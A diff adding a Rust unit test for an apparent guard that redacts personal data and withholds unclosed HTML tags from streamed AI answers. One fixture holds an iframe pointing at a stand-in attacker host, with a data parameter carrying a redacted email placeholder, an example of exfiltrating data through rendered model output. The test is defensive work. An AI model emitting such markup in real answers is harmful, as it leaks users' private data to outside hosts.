@@ -850,6 +850,34 @@ mod tests {
         }
     }
 
+    /// A tag the answer ends in without its `>` is judged at the
+    /// end of the stream as if closed there; a placeholder in it stays.
+    #[test]
+    fn tags_left_open_at_the_end_are_withheld_in_streams() {
+        let redactor = pii::Redactor::standard();
+        let mut redaction = pii::Redaction::default();
+        let placeholder = redactor.redact("ann@example.com", &mut redaction);
+        for guard in [guarded(AnswerGuard::Redact), None] {
+            let answer = format!(
+                "Done.\n\n<iframe src=\"https://evil.example/?d=MARKER {placeholder}\"\n\nplain text"
+            );
+            let (tx, mut rx) = mpsc::unbounded_channel();
+            let with_guard = guard.is_some();
+            let deltas = Deltas::new(tx, Some(redaction.clone()), guard);
+            stream(&answer, &deltas, 3);
+            let all = collect(&mut rx).concat();
+            assert!(!all.contains("ann@"), "{all}");
+            if with_guard {
+                assert!(!all.contains("<iframe"), "{all}");
+                crate::fuzz::check_guard(&answer, &all);
+            }
+        }
+        let (tx, mut rx) = mpsc::unbounded_channel();
+        let deltas = Deltas::new(tx, None, guarded(AnswerGuard::Redact));
+        stream("so a < b and x<y", &deltas, 2);
+        assert_eq!(collect(&mut rx).concat(), "so a < b and x<y");
+    }
+
     /// A private key that has no end within the held text goes out
     /// withheld, and the rest of the key is dropped up to its end.
     #[test]
